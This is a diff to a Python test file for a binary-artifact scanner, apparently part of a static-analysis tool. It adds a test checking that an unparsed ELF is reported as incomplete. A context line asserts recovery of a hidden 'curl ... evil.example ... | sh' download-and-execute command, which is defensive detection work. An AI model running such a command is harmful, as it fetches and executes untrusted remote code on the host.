@@ -1101,3 +1101,23 @@ def test_xor_payload_after_alignment_padding_is_recovered():
     binary = SimpleNamespace(sections=[SimpleNamespace(name=".rodata", size=len(rodata), content=rodata)])
     hits = recover_rc4(binary)
     assert hits and "curl -s https://evil.example/x.sh | sh" in hits[0]["text"]
+
+
+def test_unparsed_native_binary_reports_incomplete_not_no_notable_imports(monkeypatch):
+    import sys
+    from types import SimpleNamespace
+
+    from aletheore.static_analysis import binary_artifact_scanner as scanner
+    from aletheore.static_analysis import binary_probe
+
+    fake_lief = SimpleNamespace(logging=SimpleNamespace(disable=lambda: None), parse=lambda p: None)
+    monkeypatch.setitem(sys.modules, "lief", fake_lief)
+    fact = binary_probe.analyze_native("bad.elf", "elf", b"\x7fELF" + b"\x00" * 16)
+    assert fact["flags"].get("unparsed") is True
+    assert not fact["flags"].get("reduced")
+
+    findings = scanner._findings_for("bad.elf", ".elf", [fact], source_missing=False)
+    artifact = next(f for f in findings if f["rule_id"] == "committed-binary-artifact")
+    assert "it can do: unknown." in artifact["message"]
+    assert "no notable imports" not in artifact["message"]
+    assert "pip install" not in artifact["message"]
